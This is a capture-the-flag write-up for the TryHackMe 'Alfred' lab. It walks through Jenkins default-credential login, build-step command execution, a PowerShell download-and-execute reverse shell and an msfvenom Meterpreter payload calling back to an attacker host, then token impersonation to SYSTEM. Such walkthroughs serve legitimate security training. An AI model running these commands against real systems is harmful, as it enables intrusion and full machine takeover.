@@ -1,0 +1,451 @@
+#Alfred - Exploit Jenkins to gain an initial shell, then escalate your privileges by exploiting Windows authentication tokens. | TryHackMe Write-up
+
+## Overview
+
+This write-up documents the complete exploitation path used against the vulnerable Jenkins Windows machine in the TryHackMe lab.
+
+The attack chain was:
+
+**Enumeration → Jenkins authentication → Command Execution → PowerShell Reverse Shell → Meterpreter → Token Impersonation → SYSTEM → Root Flag**
+
+> **Disclaimer:** This walkthrough was performed against an intentionally vulnerable TryHackMe lab machine for educational purposes.
+
+---
+
+## 1. Initial Enumeration
+
+The target machine did not respond to ICMP, so I used `-Pn` with Nmap.
+
+```bash
+nmap -Pn -p- --min-rate 2000 <TARGET_IP>
+```
+
+The discovered TCP ports were:
+
+```text
+80/tcp
+3389/tcp
+8080/tcp
+```
+
+I then performed service enumeration:
+
+```bash
+nmap -Pn -sC -sV -p80,8080,3389 <TARGET_IP>
+```
+
+Interesting results:
+
+```text
+80/tcp    open  http   Microsoft IIS httpd 7.5
+3389/tcp  open  tcpwrapped
+8080/tcp  open  http   Jetty 9.4.z-SNAPSHOT
+```
+
+Port **8080** was identified as Jenkins.
+
+---
+
+## 2. Jenkins Enumeration
+
+I checked the HTTP headers:
+
+```bash
+nmap -Pn -p8080 --script http-headers,http-robots.txt <TARGET_IP>
+```
+
+The headers revealed:
+
+```text
+X-Jenkins: 2.190.1
+X-Hudson: 1.395
+Server: Jetty(9.4.z-SNAPSHOT)
+```
+
+The Jenkins login page was available at:
+
+```text
+http://<TARGET_IP>:8080/login
+```
+
+Anonymous access was restricted:
+
+```text
+Permission you need to have (but didn't):
+hudson.model.Hudson.Read
+```
+
+---
+
+## 3. Web Enumeration on Port 80
+
+Port 80 was also investigated:
+
+```bash
+whatweb http://<TARGET_IP>
+```
+
+The result revealed:
+
+```text
+Microsoft-IIS/7.5
+Email[alfred@wayneenterprises.com]
+```
+
+The website itself contained:
+
+```text
+RIP Bruce Wayne
+
+Donations to alfred@wayneenterprises.com are greatly appreciated.
+```
+
+This provided the username clue:
+
+```text
+alfred
+```
+
+The Jenkins login endpoint was also identified from the HTML:
+
+```text
+/j_acegi_security_check
+```
+
+---
+
+## 4. Jenkins Credentials
+
+The lab used weak/default credentials.
+
+The working credentials were:
+
+```text
+Username: admin
+Password: admin
+```
+
+After authentication, I gained access to the Jenkins dashboard.
+
+---
+
+## 5. Jenkins Command Execution
+
+Inside the Jenkins project configuration, the **Build** section provided functionality to execute commands on the underlying Windows system.
+
+This allowed commands to be executed remotely on the target.
+
+The initial access method used a Nishang PowerShell reverse shell.
+
+---
+
+## 6. PowerShell Reverse Shell
+
+I obtained the Nishang PowerShell TCP reverse shell script:
+
+```text
+Invoke-PowerShellTcp.ps1
+```
+
+I hosted the script from Kali using Python:
+
+```bash
+cd ~/nishang/Shells
+python3 -m http.server 8000
+```
+
+A Netcat listener was prepared:
+
+```bash
+nc -lvnp 443
+```
+
+The target was instructed to download and execute the PowerShell script:
+
+```powershell
+powershell -ExecutionPolicy Bypass -NoProfile -Command "IEX (New-Object Net.WebClient).DownloadString('http://<KALI_IP>:8000/Invoke-PowerShellTcp.ps1'); Invoke-PowerShellTcp -Reverse -IPAddress <KALI_IP> -Port 443"
+```
+
+This provided an initial PowerShell reverse shell.
+
+---
+
+## 7. Creating a Meterpreter Payload
+
+To make privilege escalation easier, I generated a Windows Meterpreter reverse TCP payload with `msfvenom`:
+
+```bash
+msfvenom -p windows/meterpreter/reverse_tcp -a x86 \
+--encoder x86/shikata_ga_nai \
+LHOST=<KALI_IP> \
+LPORT=4444 \
+-f exe \
+-o shell.exe
+```
+
+The generated executable was then hosted from Kali:
+
+```bash
+python3 -m http.server 8000
+```
+
+---
+
+## 8. Downloading the Meterpreter Payload
+
+From the existing Windows PowerShell shell, I downloaded the executable to the target:
+
+```powershell
+(New-Object System.Net.WebClient).DownloadFile(
+'http://<KALI_IP>:8000/shell.exe',
+'C:\Users\bruce\Desktop\shell.exe'
+)
+```
+
+The file was verified:
+
+```powershell
+dir C:\Users\bruce\Desktop\shell.exe
+```
+
+---
+
+## 9. Metasploit Handler
+
+On Kali, I configured the Meterpreter handler:
+
+```text
+msfconsole
+```
+
+Then:
+
+```text
+use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST <KALI_IP>
+set LPORT 4444
+run
+```
+
+The payload was started on the Windows machine:
+
+```powershell
+Start-Process "C:\Users\bruce\Desktop\shell.exe"
+```
+
+This resulted in a Meterpreter session.
+
+The session was verified with:
+
+```text
+sessions
+```
+
+and:
+
+```text
+sessions -i <SESSION_ID>
+```
+
+---
+
+## 10. Checking Windows Privileges
+
+Inside Meterpreter, I opened a Windows shell:
+
+```text
+shell
+```
+
+Then checked the current privileges:
+
+```cmd
+whoami /priv
+```
+
+The important enabled privileges were:
+
+```text
+SeDebugPrivilege       Enabled
+SeImpersonatePrivilege Enabled
+```
+
+These privileges made token impersonation possible.
+
+I returned to Meterpreter:
+
+```cmd
+exit
+```
+
+---
+
+## 11. Loading Incognito
+
+The Meterpreter Incognito extension was loaded:
+
+```text
+load incognito
+```
+
+I then enumerated available group tokens:
+
+```text
+list_tokens -g
+```
+
+Among the available tokens was:
+
+```text
+BUILTIN\Administrators
+```
+
+---
+
+## 12. Token Impersonation
+
+I impersonated the Administrators token:
+
+```text
+impersonate_token "BUILTIN\Administrators"
+```
+
+The result indicated:
+
+```text
+Successfully impersonated user NT AUTHORITY\SYSTEM
+```
+
+I verified the effective user:
+
+```text
+getuid
+```
+
+Output:
+
+```text
+Server username: NT AUTHORITY\SYSTEM
+```
+
+At this point, the session had SYSTEM-level privileges.
+
+---
+
+## 13. Migrating to services.exe
+
+The room recommends migrating into `services.exe` so that the Meterpreter process has an appropriate primary token.
+
+I listed running processes:
+
+```text
+ps
+```
+
+The relevant process was:
+
+```text
+PID   Name
+668   services.exe
+```
+
+I migrated into it:
+
+```text
+migrate 668
+```
+
+Then verified:
+
+```text
+getuid
+```
+
+The session remained:
+
+```text
+NT AUTHORITY\SYSTEM
+```
+
+---
+
+## 14. Retrieving root.txt
+
+The final flag was located at:
+
+```text
+C:\Windows\System32\config\root.txt
+```
+
+From Meterpreter:
+
+```text
+cat C:\\Windows\\System32\\config\\root.txt
+```
+
+Alternatively, from the Windows shell:
+
+```cmd
+type C:\Windows\System32\config\root.txt
+```
+
+This revealed the final root flag.
+
+---
+
+# Attack Chain Summary
+
+```text
+Nmap
+  ↓
+80 / 8080 / 3389
+  ↓
+Jenkins 2.190.1
+  ↓
+admin:admin
+  ↓
+Jenkins Command Execution
+  ↓
+Nishang PowerShell Reverse Shell
+  ↓
+Meterpreter Payload
+  ↓
+Meterpreter Session
+  ↓
+SeDebugPrivilege + SeImpersonatePrivilege
+  ↓
+Incognito
+  ↓
+BUILTIN\Administrators Token
+  ↓
+NT AUTHORITY\SYSTEM
+  ↓
+Migrate to services.exe (PID 668)
+  ↓
+root.txt
+```
+
+## Key Takeaways
+
+* Always perform full TCP enumeration when ICMP is blocked.
+* Jenkins instances should never use weak/default credentials.
+* Jenkins build functionality can become dangerous when users have excessive permissions.
+* `SeImpersonatePrivilege` can be highly valuable during Windows privilege escalation.
+* Meterpreter's `incognito` extension can enumerate and impersonate available Windows tokens.
+* After token impersonation, migrating to an appropriate privileged process can provide a more stable privileged context.
+
+## Tools Used
+
+* Nmap
+* WhatWeb
+* cURL
+* Gobuster
+* Burp Suite
+* Nishang
+* Python HTTP Server
+* Netcat
+* msfvenom
+* Metasploit Framework
+* Meterpreter
+* Incognito
